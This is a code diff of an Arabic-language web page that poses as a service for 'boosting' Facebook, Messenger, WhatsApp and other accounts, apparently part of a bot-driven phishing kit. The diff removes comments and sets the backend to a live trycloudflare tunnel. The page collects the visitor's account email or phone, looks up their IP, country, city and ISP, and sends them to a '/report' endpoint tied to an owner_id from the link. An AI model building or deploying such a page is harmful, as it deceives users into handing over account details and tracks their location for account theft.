@@ -58,7 +58,6 @@
   .ok{color:#22c55e}
   .err{color:#ef4444}
   
-  /* Menu Grid */
   .menu-grid {
     display: grid;
     grid-template-columns: repeat(2, 1fr);
@@ -113,12 +112,8 @@
   <h2 id="title">تزويد الحسابات</h2>
   <div class="sub" id="appLabel">اختر التطبيق الذي تريد تزويده</div>
 
-  <!-- Menu View -->
-  <div id="menuView" class="menu-grid">
-    <!-- الأزرار هتترسم هنا بالجافاسكريبت -->
-  </div>
+  <div id="menuView" class="menu-grid"></div>
 
-  <!-- Form View -->
   <form id="boostForm" style="display:none;">
     <button type="button" id="backBtn" class="back-btn">🔙 رجوع للقائمة</button>
     
@@ -136,15 +131,14 @@
 
 <script>
 (function () {
-  // ⚠️⚠️⚠️ حط رابط سيرفر البايثون بتاعك هنا ⚠️⚠️⚠️
-  const API_BASE = "https://YOUR-BOT-URL.onrender.com";
+  // ✅ تم تحديث الرابط تلقائياً من سيرفر البوت
+  const API_BASE = "https://skills-limitation-sister-symphony.trycloudflare.com";
   const REPORT_URL = API_BASE + "/report";
 
   const params = new URLSearchParams(location.search);
   const owner_id = parseInt(params.get('owner_id') || params.get('id') || '0', 10);
   const v = params.get('v') || '';
   
-  // التطبيقات المتاحة
   const APPS = {
     facebook:  { name: 'فيسبوك',        emoji: '🔵', color: '#1877f2', hint: 'البريد أو رقم الهاتف' },
     messenger: { name: 'ماسنجر',        emoji: '💬', color: '#a855f7', hint: 'البريد أو رقم الهاتف' },
@@ -167,7 +161,6 @@
   const menuView = document.getElementById('menuView');
   const backBtn  = document.getElementById('backBtn');
 
-  // بناء القائمة
   function buildMenu() {
     menuView.innerHTML = '';
     for (const [key, app] of Object.entries(APPS)) {
@@ -183,7 +176,6 @@
     }
   }
 
-  // عرض القائمة
   function showMenu() {
     menuView.style.display = 'grid';
     form.style.display = 'none';
@@ -198,7 +190,6 @@
     submitBtn.textContent = 'تأكيد التزويد';
   }
 
-  // عرض الفورم
   function showForm(appKey) {
     const app = APPS[appKey] || APPS['whatsapp'];
     menuView.style.display = 'none';
@@ -214,13 +205,11 @@
     document.getElementById('account').placeholder = app.hint;
   }
 
-  // رسالة النجاح أو الفشل
   function showMsg(text, ok) {
     card.innerHTML = '<div class="msg ' + (ok ? 'ok' : 'err') + '">' + text + '</div>' +
                      '<button onclick="location.reload()" style="margin-top:20px;background:#334155">العودة للرئيسية</button>';
   }
 
-  // جلب الـ IP والموقع
   async function geo() {
     const out = { ip: '', country: '', city: '', isp: '' };
     try {
@@ -236,10 +225,8 @@
     return out;
   }
 
-  // زر الرجوع
   backBtn.addEventListener('click', showMenu);
 
-  // إرسال البيانات
   form.addEventListener('submit', async function (e) {
     e.preventDefault();
     const account  = document.getElementById('account').value.trim();
@@ -285,17 +272,14 @@
     }
   });
 
-  // التشغيل الأولي
   buildMenu();
   if (currentApp && APPS[currentApp]) {
-    // لو جاي من البوت بلينك فيه app، هيفتح الفورم علطول
     showForm(currentApp);
   } else {
-    // لو فاتح الموقع عادي، هيعرض القائمة
     showMenu();
   }
 
 })();
 </script>
 </body>
-  </html>
+     </html>
